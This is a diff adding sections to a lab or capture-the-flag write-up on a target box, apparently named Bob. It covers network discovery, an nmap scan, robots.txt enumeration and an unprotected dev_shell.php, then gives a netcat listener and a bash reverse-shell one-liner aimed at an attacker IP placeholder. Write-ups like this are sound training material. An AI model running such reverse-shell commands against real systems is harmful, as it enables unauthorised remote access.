@@ -31,8 +31,7 @@ netdiscover -r 192.168.1.0/24
 ```
 
 **Findings:**
-
-![[Pasted image 20261220133450.png]]
+ ![[Pasted image 20261220133450.png]]
 
 After analyzing the results, the target was identified with the following IP and MAC address:
 
@@ -60,8 +59,44 @@ nmap -p- -sS -sC -sV --min-rate=5000 -n -Pn 192.168.1.25 -oN bob_scan.txt
 |       -n        | Disables DNS resolution, avoiding delays caused by reverse DNS lookups.                                                                                               |
 |       -Pn       | Skips host discovery and treats the target as online, even if it does not respond to the usual host discovery probes.                                                 |
 
-**Results:**
+### **2.3 Results:**
+
 ![[Pasted image 20261220134414.png]]
 
+As a result of the scan, two open ports were identified. Port **80**, hosting a web service, and port **25468** running SSH service.
 
 ---
+## 3. Enumeration
+
+After reviewing the Nmap scan results, further investigation of port **80** was carried about. The scan output revealed a robots.txt file containing four different entries.
+
+- login.php
+- dev_shell.php
+- lat_memo.hmtl
+- passwords.html
+
+![[Pasted image 20261220172926.png]]
+
+After reviewing the entries listed in the `robots.txt` file, several interesting paths were identified. One of them, `/lat_memo.html`, contains a note written by Bob indicating potential security vulnerabilities related to an unprotected web shell.
+
+![[Pasted image 20261220173343.png]]
+
+This note indicates that the investigation should focus on the **/dev_shell.php** endpoint.
+After executing the `whoami` command and confirming that it worked correctly, an attempt was made to obtain a reverse shell using Bash.
+
+![[Pasted image 20261220174232.png]]
+
+To establish the reverse shell, the first step is to execute the following command in the attacker's terminal:
+
+```
+nc -lnvp 4444
+```
+
+The following command is entered into the Dev Shell interface:
+
+```
+bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
+```
+
+![[Pasted image 20261220175332.png]]
+![[Pasted image 20261220175348.png]]
